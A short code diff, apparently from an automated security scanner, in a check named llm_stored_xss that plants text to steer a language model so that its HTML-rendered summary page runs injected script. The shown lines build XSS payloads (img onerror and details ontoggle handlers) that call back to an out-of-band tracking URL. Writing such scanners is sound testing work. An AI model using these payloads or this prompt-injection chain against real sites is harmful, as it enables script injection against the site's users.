@@ -208,7 +208,7 @@ def llm_stored_xss(ctx):
     hyp = Hypothesis("chain_llm_stored_xss", f"{ind['review_path']} -> {page['path']}",
                      "planted text steers the model, and the summary page renders the model's words as HTML")
     product = "3"
-    for evasion in (0, 1):
+    for evasion in ctx.levels(2):
         token = ctx.oob.new_token()
         html = (f"<img src=x onerror=\"{P.js_callback(ctx.oob.url(token))}\">" if evasion == 0
                 else f"<details open ontoggle=\"{P.js_callback(ctx.oob.url(token), 1)}\">")
